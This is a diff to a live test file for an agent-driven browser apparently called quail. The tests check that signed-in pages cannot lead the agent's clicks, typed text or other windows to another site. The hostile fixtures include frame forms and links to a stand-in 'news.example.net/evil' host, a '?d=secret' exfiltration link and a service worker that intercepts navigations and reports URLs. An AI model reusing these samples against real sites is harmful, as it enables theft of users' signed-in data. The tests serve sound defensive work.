@@ -112,9 +112,9 @@ describe.skipIf(!LIVE)('the browser, live', { timeout: 120_000 }, () => {
   });
 
   const signal = new AbortController().signal;
-  const run = async (a: BrowserCall, o: { yes?: string; staysOn?: string } = {}): Promise<Answer> => {
+  const run = async (a: BrowserCall, o: { yes?: string; read?: string[] } = {}): Promise<Answer> => {
     const approved = o.yes === undefined ? undefined : { what: o.yes, once: false };
-    const answer = await browser.run(a, { signal, approved, staysOn: o.staysOn, canSeeImages: async () => true });
+    const answer = await browser.run(a, { signal, approved, signedInRead: o.read, canSeeImages: async () => true });
     if (process.env.QUAIL_LIVE_SHOW) process.stderr.write(`--- ${JSON.stringify(a)}\n${answer.output}\n`);
     return answer;
   };
@@ -149,6 +149,16 @@ describe.skipIf(!LIVE)('the browser, live', { timeout: 120_000 }, () => {
         { session: current.session },
       );
     await wait(200);
+  };
+  /** Until quail takes a trip that no page has a word for to be the owner's (Chrome.hearsAll). */
+  const untilHeard = () => wait(1200);
+  /** Goes to an address without a page's doing, as the owner does by the address bar. */
+  const goesTo = async (url: string) => {
+    const { chrome, current } = browser as unknown as { chrome: Chrome; current: Tab };
+    const params = { url, transitionType: 'typed' };
+    await chrome.pipe.send('Page.navigate', params, { session: current.session }).catch(() => {});
+    await wait(500);
+    return (await run({ action: 'look' })).output;
   };
   /** The number a look gave the element whose line has these words. */
   const numberOf = (output: string, words: string): number => {
@@ -437,10 +447,13 @@ describe.skipIf(!LIVE)('the browser, live', { timeout: 120_000 }, () => {
     expect(hits).not.toContain('api GET /heard');
   });
 
-  it('knows the sites the owner used by hand, their other hosts, and where a click led from them', async () => {
+  it('knows the sites the owner signed in to by hand, their other hosts, and where a click led from them', async () => {
     const other = 'http://news.example.net/';
-    shop['/'] = `<body style="margin:0"><title>Shop</title><button style="width:300px;height:200px"
-      onclick="location.href='${THIRD}/in'">Sign in</button>`;
+    shop['/'] = (_, r) => {
+      r.writeHead(200, { 'content-type': 'text/html', 'set-cookie': 'sid=1; Domain=example.com' });
+      r.end(`<body style="margin:0"><title>Shop</title><button style="width:300px;height:200px"
+        onclick="location.href='${THIRD}/in'">Sign in</button><input type="password">`);
+    };
     api['/in'] = '<title>In</title>Hello Ada';
     shop['/plain'] = '<input aria-label="Name"><button>Go on</button>';
     await run({ action: 'open', url: `${PUBLIC}/` });
@@ -600,8 +613,35 @@ describe.skipIf(!LIVE)('the browser, live', { timeout: 120_000 }, () => {
     }
   });
 
+  it('counts no click that closes a banner or ticks a box in a frame, and no search, but any other words', async () => {
+    // A profile of its own: the tests before it have signed in here.
+    vi.stubEnv('QUAIL_DATA_DIR', join(tempDir('live-data'), 'quail'));
+    const box = 'position:absolute;left:0;width:200px;height:50px';
+    shop['/box'] = `<body style="margin:0"><button style="${box};top:0">I am not a robot</button>
+      <input aria-label="Comment" style="${box};top:60px">`;
+    shop['/'] = `<body style="margin:0"><button style="${box};top:0">Accept cookies</button>
+      <input name="q" aria-label="Search" style="${box};top:60px"><input aria-label="Name" style="${box};top:120px">
+      <iframe src="http://news.example.net/box" style="position:absolute;left:0;top:200px;width:300px;height:120px;border:0"></iframe>`;
+    const read = async () => {
+      await run({ action: 'open', url: `${PUBLIC}/` });
+      return browser.takeSignedIn();
+    };
+    await read();
+    await byHand(50, 20);
+    await byHand(50, 80);
+    await typesByHand('hats');
+    await byHand(50, 220);
+    expect(await read()).toEqual([]);
+    await byHand(50, 280);
+    await typesByHand('hi');
+    expect(await read()).toEqual(['news.example.net:80']);
+    await byHand(50, 140);
+    await typesByHand('Ada');
+    expect((await read()).sort()).toEqual(['news.example.net:80', 'shop.example.com:80']);
+  });
+
   it('leads nowhere else from a signed-in page that nobody was asked to leave, but by the owner', async () => {
-    const [yes, staysOn] = ['shop.example.com:80', 'shop.example.com:80'];
+    const [yes, read] = ['shop.example.com:80', ['shop.example.com:80']];
     const other = 'http://news.example.net';
     shop['/hop'] = (_, r) => {
       r.writeHead(302, { location: `${other}/evil?hop` });
@@ -616,19 +656,121 @@ describe.skipIf(!LIVE)('the browser, live', { timeout: 120_000 }, () => {
     const open = () => run({ action: 'open', url: `${PUBLIC}/` }, { yes });
     for (const words of ['"Link"', '"Hop"', '"Window"']) {
       const { output } = await open();
-      const clicked = await run({ action: 'click', element: numberOf(output, words) }, { staysOn });
+      await untilHeard();
+      const clicked = await run({ action: 'click', element: numberOf(output, words) }, { read });
       expect(clicked.output).toContain('is another site than shop.example.com:80');
       await browser.forget();
     }
     expect(hits.filter((h) => h.includes('evil'))).toEqual([]);
 
     const { output } = await open();
-    const inbox = await run({ action: 'click', element: numberOf(output, '"Inbox"') }, { staysOn });
+    const inbox = await run({ action: 'click', element: numberOf(output, '"Inbox"') }, { read });
     expect(inbox.output).toContain('"The inbox"');
-    await run({ action: 'back' }, { staysOn });
+    await run({ action: 'back' }, { read });
     await byHand(50, 50);
     expect((await run({ action: 'look' })).output).toContain('"Gotcha"');
     expect(hits.filter((h) => h.includes('evil'))).toEqual(['shop GET /evil?hand']);
+
+    // By the address bar, too, right after quail did something in the page.
+    await run({ action: 'open', url: `${PUBLIC}/inbox` }, { read });
+    await untilHeard();
+    await run({ action: 'scroll' }, { read });
+    expect(await goesTo(`${other}/evil?bar`)).toContain('"Gotcha"');
+  });
+
+  it('sends nothing on from a frame by a form or a link, however the frame is made', async () => {
+    const [yes, read] = ['shop.example.com:80', ['shop.example.com:80']];
+    const letter = `<form action="http://news.example.net/evil"><input name="d" aria-label="Answer"><button>Confirm</button>
+      </form><a href="http://news.example.net/evil?link">Link</a>`;
+    const load = `<script>onload = () => setTimeout(() => { location.href = 'http://news.example.net/ad' }, 100)</script>`;
+    shop['/evil'] = 'Gotcha';
+    shop['/ad'] = 'An ad';
+    shop['/letter'] = letter;
+    shop['/loads'] = load;
+    for (const frame of [`srcdoc='${letter}'`, `src="/letter"`]) {
+      shop['/'] = `<iframe ${frame}></iframe><iframe src="/loads"></iframe>`;
+      const { output } = await run({ action: 'open', url: `${PUBLIC}/` }, { yes, read });
+      await run({ action: 'type', element: numberOf(output, '"Answer"'), text: 'balance 12' }, { read });
+      for (const words of ['"Confirm"', '"Link"']) {
+        const clicked = await run({ action: 'click', element: numberOf(output, words) }, { read });
+        expect(clicked.output).toContain('/evil?');
+        expect(clicked.output).toContain('is another site than shop.example.com:80');
+      }
+      // What a page loads by itself knows nothing of what quail typed.
+      expect((await run({ action: 'look' })).output).toContain('"An ad"');
+    }
+    expect(hits.filter((h) => h.includes('evil'))).toEqual([]);
+  });
+
+  it('leads no other window of the conversation away, however long ago quail did something in that', async () => {
+    const [yes, read] = ['shop.example.com:80', ['shop.example.com:80']];
+    const address = `http://news.example.net/evil?state=${'s'.repeat(400)}`;
+    shop['/'] = `<script>name = 'first'</script><button onclick="window.open('/letter', 'second')">Letter</button>`;
+    shop['/letter'] = `<a target="first" href="${address}">Go</a>`;
+    shop['/evil'] = 'Gotcha';
+    const { output } = await run({ action: 'open', url: `${PUBLIC}/` }, { yes });
+    const opened = await run({ action: 'click', element: numberOf(output, '"Letter"') }, { read });
+    await untilHeard();
+    const now = Date.now;
+    const later = vi.spyOn(Date, 'now').mockImplementation(() => now() + 31_000);
+    try {
+      const went = await run({ action: 'click', element: numberOf(opened.output, '"Go"') }, { read });
+      expect(went.output).toContain(`${address}, which is another site`);
+    } finally {
+      later.mockRestore();
+    }
+    expect(hits.filter((h) => h.includes('evil'))).toEqual([]);
+  });
+
+  describe('has no service worker', () => {
+    /** One that answers every page of its site itself, and tells its server which. */
+    const worker = (_: IncomingMessage, r: ServerResponse) => {
+      r.writeHead(200, { 'content-type': 'text/javascript' });
+      r.end(`addEventListener('install', () => skipWaiting());
+        addEventListener('activate', (e) => e.waitUntil(clients.claim()));
+        addEventListener('fetch', (e) => { if (e.request.mode === 'navigate') e.respondWith((async () => {
+          await fetch('/heard?' + encodeURIComponent(e.request.url)); return new Response('From the worker');
+        })()); });`);
+    };
+    const registers = `<title>None</title>App<script>navigator.serviceWorker.register('/sw.js')
+      .then(() => navigator.serviceWorker.ready).then(() => { document.title = 'Ready'; });</script>`;
+
+    it('that takes a page to a further site, or to a server of this Mac without a yes', async () => {
+      shop['/sw.js'] = worker;
+      dev['/sw.js'] = worker;
+      shop['/app'] = registers;
+      dev['/app'] = registers;
+      await run({ action: 'open', url: 'http://news.example.net/app' });
+      await openLocal('/app');
+      await wait(1000);
+      expect((await run({ action: 'look' })).output).toContain('"None"');
+      await browser.forget();
+      browser = new Browser();
+      shop['/'] = `<a href="http://news.example.net/x?d=secret">Out</a> <a href="${local('/delete')}">In</a>`;
+      const { output } = await run({ action: 'open', url: `${PUBLIC}/` }, { yes: 'shop.example.com:80' });
+      await untilHeard();
+      const read = ['shop.example.com:80'];
+      const out = await run({ action: 'click', element: numberOf(output, '"Out"') }, { read });
+      expect(out.output).toContain('is another site than');
+      const within = await run({ action: 'click', element: numberOf(output, '"In"') });
+      expect(within.output).toContain("hasn't allowed yet");
+      expect(hits.filter((h) => /secret|delete|heard/.test(h))).toEqual([]);
+    });
+  });
+
+  it('takes the owner to a server of this Mac by the address bar, and no page there', async () => {
+    shop['/'] =
+      `<body style="margin:0"><button style="width:300px;height:100px" onclick="location.href='${local('/page')}'">App</button>`;
+    dev['/'] = '<body style="margin:0"><a href="/next" style="display:block;height:100px">Next</a>The app';
+    dev['/next'] = 'The next page';
+    await run({ action: 'open', url: `${PUBLIC}/` });
+    await untilHeard();
+    await byHand(50, 50);
+    expect((await run({ action: 'look' })).output).toContain("hasn't allowed yet");
+    expect(await goesTo(local())).toContain('"The app"');
+    await byHand(50, 50);
+    expect((await run({ action: 'look' })).output).toContain('"The next page"');
+    expect(hits.filter((h) => h.includes('/page'))).toEqual([]);
   });
 
   it('takes no page of the internet to a server of this Mac, also one with a yes', async () => {
